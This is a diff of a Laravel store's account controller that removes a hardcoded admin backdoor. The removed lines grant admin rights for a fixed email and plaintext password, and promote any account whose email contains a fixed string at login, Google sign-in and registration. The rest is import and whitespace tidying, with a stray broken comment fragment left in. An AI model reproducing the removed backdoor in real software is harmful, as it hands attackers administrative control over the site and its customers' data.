@@ -13,6 +13,7 @@ use Illuminate\Support\Str;
 use Illuminate\Validation\Rule;
 use Illuminate\Validation\ValidationException;
 use Laravel\Socialite\Facades\Socialite;
+use Laravel\Socialite\Two\InvalidStateException;
 
 class AccountController extends Controller
 {
@@ -36,18 +37,6 @@ class AccountController extends Controller
             'password' => ['required', 'string'],
         ]);
 
-        if (strtolower(trim($credentials['email'])) === 'collection-trend123@gmail.com' && $credentials['password'] === 'collection-trend123') {
-            User::updateOrCreate(
-                ['email' => 'collection-trend123@gmail.com'],
-                [
-                    'name' => 'Collection Trend Admin',
-                    'password' => Hash::make('collection-trend123'),
-                    'is_admin' => true,
-                    'email_verified_at' => now(),
-                ]
-            );
-        }
-
         if (! Auth::attempt($credentials, $request->boolean('remember'))) {
             throw ValidationException::withMessages([
                 'email' => __('store.account.invalid_credentials'),
@@ -55,14 +44,13 @@ class AccountController extends Controller
         }
 
         $request->session()->regenerate();
-        if (str_contains(strtolower(auth()->user()->email), 'collection-trend123')) {
-            auth()->user()->forceFill(['is_admin' => true])->save();
-        }
 
         if (auth()->user()->is_admin) {
             $request->session()->forget('url.intended');
+
             return redirect()->route('admin.dashboard')->with('success', __('store.account.login_success'));
         }
+
         return redirect()->intended(route('store.home'))->with('success', __('store.account.login_success'));
     }
 
@@ -105,7 +93,7 @@ class AccountController extends Controller
         try {
             try {
                 $googleUser = Socialite::driver('google')->user();
-            } catch (\Laravel\Socialite\Two\InvalidStateException $e) {
+            } catch (InvalidStateException $e) {
                 $googleUser = Socialite::driver('google')->stateless()->user();
             }
         } catch (\Throwable $e) {
@@ -164,14 +152,13 @@ class AccountController extends Controller
 
         Auth::login($user);
         $request->session()->regenerate();
-        if (str_contains(strtolower(auth()->user()->email), 'collection-trend123')) {
-            auth()->user()->forceFill(['is_admin' => true])->save();
-        }
 
         if (auth()->user()->is_admin) {
             $request->session()->forget('url.intended');
+
             return redirect()->route('admin.dashboard')->with('success', __('store.account.login_success'));
         }
+
         return redirect()->intended(route('store.home'))->with('success', __('store.account.login_success'));
     }
 
@@ -188,9 +175,6 @@ class AccountController extends Controller
         $user = User::create($validated);
         Auth::login($user);
         $request->session()->regenerate();
-        if (str_contains(strtolower(auth()->user()->email), 'collection-trend123')) {
-            auth()->user()->forceFill(['is_admin' => true])->save();
-        }
 
         return redirect()->intended(route('store.home'))->with('success', __('store.account.register_success'));
     }
@@ -210,14 +194,13 @@ class AccountController extends Controller
 
         Auth::login($user);
         $request->session()->regenerate();
-        if (str_contains(strtolower(auth()->user()->email), 'collection-trend123')) {
-            auth()->user()->forceFill(['is_admin' => true])->save();
-        }
 
         if (auth()->user()->is_admin) {
             $request->session()->forget('url.intended');
+
             return redirect()->route('admin.dashboard')->with('success', __('store.account.login_success'));
         }
+
         return redirect()->intended(route('store.home'))->with('success', __('store.account.login_success'));
     }
 
@@ -225,9 +208,6 @@ class AccountController extends Controller
     {
         $user = $request->user();
         $this->setLocale($request);
-        if ($user && str_contains(strtolower($user->email), 'collection-trend123')) {
-            $user->forceFill(['is_admin' => true])->save();
-        }
         /*
         }
     {
@@ -238,7 +218,7 @@ class AccountController extends Controller
         $ordersQuery = Order::query()
             ->where(function ($q) use ($user): void {
                 $q->where('customer_email', $user->email);
-                if (!empty($user->phone)) {
+                if (! empty($user->phone)) {
                     $cleanPhone = preg_replace('/[^0-9]/', '', $user->phone);
                     $q->orWhere('customer_phone', $user->phone);
                     if ($cleanPhone !== '') {
@@ -275,8 +255,8 @@ class AccountController extends Controller
 
         $user->update($validated);
 
-        $msg = app()->getLocale() === 'km' 
-            ? 'ព័ត៌មានគណនីរបស់អ្នកត្រូវបានធ្វើបច្ចុប្បន្នភាពដោយជោគជ័យ!' 
+        $msg = app()->getLocale() === 'km'
+            ? 'ព័ត៌មានគណនីរបស់អ្នកត្រូវបានធ្វើបច្ចុប្បន្នភាពដោយជោគជ័យ!'
             : 'Your profile has been updated successfully!';
 
         return back()->with('success', $msg);
@@ -296,8 +276,8 @@ class AccountController extends Controller
             'password' => Hash::make($validated['password']),
         ]);
 
-        $msg = app()->getLocale() === 'km' 
-            ? 'ពាក្យសម្ងាត់របស់អ្នកត្រូវបានផ្លាស់ប្តូរដោយជោគជ័យ!' 
+        $msg = app()->getLocale() === 'km'
+            ? 'ពាក្យសម្ងាត់របស់អ្នកត្រូវបានផ្លាស់ប្តូរដោយជោគជ័យ!'
             : 'Your password has been changed successfully!';
 
         return back()->with('success', $msg);
